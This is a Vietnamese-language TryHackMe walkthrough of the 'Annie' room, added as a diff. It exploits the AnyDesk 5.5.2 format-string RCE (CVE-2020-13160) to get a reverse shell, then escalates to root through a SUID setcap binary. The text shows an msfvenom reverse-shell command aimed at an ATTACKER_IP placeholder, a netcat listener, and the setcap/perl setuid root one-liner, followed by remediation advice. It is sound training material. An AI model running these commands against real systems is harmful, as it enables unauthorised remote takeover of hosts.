@@ -1,0 +1,110 @@
+---
+title: 'Annie'
+description: 'Một client AnyDesk 5.5.2 phơi bày một format-string RCE qua cổng UDP discovery (CVE-2020-13160); sau một reverse shell dưới annie, một SUID setcap được lạm dụng để cấp cap_setuid cho perl cho một root tức thì.'
+date: 2026-03-05
+platform: tryhackme
+room: 'Annie'
+roomUrl: 'https://tryhackme.com/room/annie'
+difficulty: medium
+tags:
+  - 'cve'
+  - 'rce'
+  - 'network-protocol'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'insecure privileged service'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Annie" trên TryHackMe. Box chạy một client AnyDesk 5.5.2, có một format-string remote code execution trong dịch vụ discovery UDP (CVE-2020-13160). Một packet không xác thực cho một reverse shell dưới_ _`annie`\*\*, và một SUID_ _`setcap`_ _sau đó bị lạm dụng để cấp_ _`cap_setuid`_ _cho perl — một root tức thì._
+
+> Annie là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Cả hai flag hiển thị dưới dạng `THM{<redacted>}` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 7070 cho thấy một cert TLS **AnyDesk Client** → AnyDesk dùng UDP **50001–50003** cho discovery; `nmap -sU` xác nhận **50001/udp** mở → **AnyDesk 5.5.2** có một **format-string RCE** (CVE-2020-13160) trong việc xử lý discovery packet → chạy PoC công khai với shellcode msfvenom để có reverse shell dưới **annie** (user flag) → một SUID **`/sbin/setcap`** cho bất kỳ user nào cấp file capabilities, nên `setcap cap_setuid+ep /usr/bin/perl` rồi `perl ... POSIX::setuid(0); exec '/bin/sh'` cho **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH và, một cách tố cáo, một cert TLS **AnyDesk Client** trên 7070:
+
+```text
+22/tcp   open  ssh            OpenSSH 7.6p1 Ubuntu
+7070/tcp open  ssl/realserver # ssl-cert commonName=AnyDesk Client
+```
+
+Discovery của AnyDesk chạy qua UDP trong dải 50001–50003; một lượt quét UDP xác nhận **50001/udp** mở.
+
+### **Lỗ hổng**
+
+Cả box là một CVE phía client duy nhất, không xác thực: **AnyDesk 5.5.2** dính một lỗi format-string trong cách nó parse discovery packet, cho remote code execution. Privesc là một SUID binary nguy hiểm.
+
+<Callout type="insight">
+
+Bộ xử lý discovery packet đưa các trường do kẻ tấn công kiểm soát vào một format string, nên các specifier `%n`/`%x` cấu tạo (cộng shellcode) làm hỏng bộ nhớ và chuyển hướng thực thi — CVE-2020-13160. Nó không cần xác thực; một packet UDP tới 50001 là đủ. Trên host, món quà thực là một **SUID** **`setcap`**: ai chạy được `setcap` có thể cấp `cap_setuid` cho bất kỳ binary nào, biến một interpreter thành một root shell.
+
+</Callout>
+
+### **Bước 1 — AnyDesk format-string RCE → shell dưới annie (user flag)**
+
+Tạo shellcode (bad chars `\x00\x25\x26`) và bắn PoC công khai vào UDP 50001:
+
+```text
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 -b "\x00\x25\x26" -f python -v shellcode
+# paste shellcode into the AnyDesk 5.5.2 PoC (scryh), set ip/port
+nc -lvnp 4444
+python2 exploit.py   # -> reverse shell
+annie@desktop:~$ cat user.txt   # THM{<redacted>}
+```
+
+### **Bước 2 — SUID setcap → cap_setuid trên perl → root**
+
+Một lượt quét SUID cho thấy `/sbin/setcap` là SUID. Dùng nó để cấp `cap_setuid` cho perl, rồi sinh một root shell:
+
+```text
+annie@desktop:/$ find / -type f -perm -04000 2>/dev/null | grep setcap
+# /sbin/setcap
+/sbin/setcap cap_setuid+ep /usr/bin/perl
+perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'
+# id -> uid=0(root)
+# cat /root/root.txt -> THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một kẻ tấn công chưa xác thực đạt remote code execution vào client AnyDesk 5.5.2 (CVE-2020-13160) chỉ với một packet UDP. Một SUID `setcap` sau đó cho phép bất kỳ user local nào cấp `cap_setuid` cho một interpreter và thành root — xâm phạm host hoàn toàn mà không cần credential.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Vá AnyDesk** quá 5.5.2 và không phơi bày các cổng discovery (50001–50003/udp) ra mạng không tin cậy.
+- **Không bao giờ để** **`setcap`** **SUID** (hay chạy được bởi user không đặc quyền) — nó có thể cấp `cap_setuid`/`cap_setgid` cho bất kỳ binary nào. Audit SUID binary và capabilities thường xuyên.
+- **Tránh** **`cap_setuid`** **trên interpreter.** perl/python với `cap_setuid` là một one-liner lên root.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một cert TLS đặt tên dịch vụ.** Cert “AnyDesk Client” chỉ thẳng vào CVE và cổng discovery UDP của nó.
+- **Phần mềm client là bề mặt tấn công.** Parser discovery của AnyDesk 5.5.2 là một RCE không xác thực.
+- **SUID** **`setcap`** **là root.** Nếu một user không đặc quyền chạy được `setcap`, họ có thể trao `cap_setuid` cho bất kỳ chương trình nào.
+
+Annie là một box một-CVE gọn với một privesc dựa trên capability gọn gàng. Cảm ơn đã đọc.
